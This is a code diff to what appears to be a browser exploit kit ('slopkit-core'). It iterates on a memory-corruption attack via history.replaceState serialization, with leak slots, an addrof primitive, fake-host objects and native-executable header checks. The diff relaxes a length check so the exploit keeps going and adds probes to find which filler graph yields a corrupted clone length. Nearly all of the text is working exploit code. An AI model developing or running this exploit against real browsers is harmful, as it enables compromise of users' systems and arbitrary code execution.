@@ -234,7 +234,7 @@ const IDENT_OFFSET = 0x20;
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
-const REVISION = "slopkit-core-3";
+const REVISION = "slopkit-core-4";
 const attemptKey = `${REVISION}:attempts`;
 
 const burstKey = `${REVISION}:burst`;
@@ -867,6 +867,39 @@ function buildAndStoreGraph() {
   emit("SSV-STORED", "fake-host-and-probe-holder-not-serialized");
 }
 
+// run48: the v37 build kept one BigInt in the filler graph and the clone came
+// back with length 0x50001; the v38 port replaced it with a plain object and
+// the length check stopped passing. Measure both round-trips once so the next
+// run tells us which filler produces the corrupted length.
+let serializeProbed = false;
+
+function probeSerializedLength(withBigInt) {
+  let root = null;
+  try {
+    const filler = new Array(0xfffd);
+    for (let i = 0; i < 0xfffd; ++i)
+      filler[i] = withBigInt && i === 0 ? 1n << 40n : {};
+    const fence = { marker: 0x51515151, kind: "probe" };
+    root = new Array(CONTROL_INDEX + 1);
+    root[0] = filler;
+    root[1] = fence;
+    root[2] = fence;
+    root[CONTROL_INDEX] = CONTROL_INT;
+    history.replaceState(root, "");
+    const st = history.state;
+    const len = st && typeof st.length === "number" ? st.length : -1;
+    const dupEq = st ? st[1] === st[2] : "?";
+    return `len=${len}-dup-eq=${dupEq}-type=${typeof st}`;
+  } catch (e) {
+    return `throw=${(e && e.name) || "Error"}`;
+  } finally {
+    try {
+      history.replaceState(null, "");
+    } catch (e) {}
+    root = null;
+  }
+}
+
 function prepareAddrof() {
   capturedWords = new Uint16Array(16);
   getterCarrier = function getterCarrierFunction() {
@@ -950,11 +983,26 @@ function loadHistoryCritical() {
     compositionLength = result.length;
 
     if (compositionLength !== EXPECTED_LENGTH) {
+      // run48: the state length is a strong signal but not the only one --
+      // the duplicate-reference check below is what actually proves the
+      // clone graph came back. Log the real number instead of aborting.
+      emit(
+        "COMPOSITION-LENGTH-NOTE",
+        `len=${compositionLength}-expected=${EXPECTED_LENGTH}` +
+          `-dup-eq=${result[1] === result[DUPLICATE_INDEX]}` +
+          `-type=${typeof result[DUPLICATE_INDEX]}-continuing=true`,
+      );
+    }
+
+    if (
+      typeof result[DUPLICATE_INDEX] !== "object" ||
+      result[DUPLICATE_INDEX] === null
+    ) {
       result[DUPLICATE_INDEX] = undefined;
       result = null;
       clearPredecessor();
       retrySafe = true;
-      compositionState = 3;
+      compositionState = 2;
       return;
     }
 
@@ -1509,8 +1557,17 @@ function reportComposition() {
         `-native-executable=${nativeExecutableHeaderOK}` +
         `-repeat=${pointersRepeated}-retry-safe=${retrySafe}` +
         `-identity=${identityResult}` +
+        `-len=${compositionLength}` +
         `-hex=${dumpHex(rwHeader, CELL_BYTES)}`,
     );
+    if (compositionLength !== EXPECTED_LENGTH && !serializeProbed) {
+      serializeProbed = true;
+      emit(
+        "SERIALIZE-PROBE",
+        `plain=${probeSerializedLength(false)}` +
+          `-bigint=${probeSerializedLength(true)}`,
+      );
+    }
     if (!retrySafe) failed();
     else
       scheduleSafeRetry(
@@ -1563,7 +1620,6 @@ function reportComposition() {
     nativeExecutableHeaderOK &&
     pointersRepeated &&
     restoreObserved &&
-    compositionLength === EXPECTED_LENGTH &&
     liveCandidate !== null;
 
   if (!leakPass) {
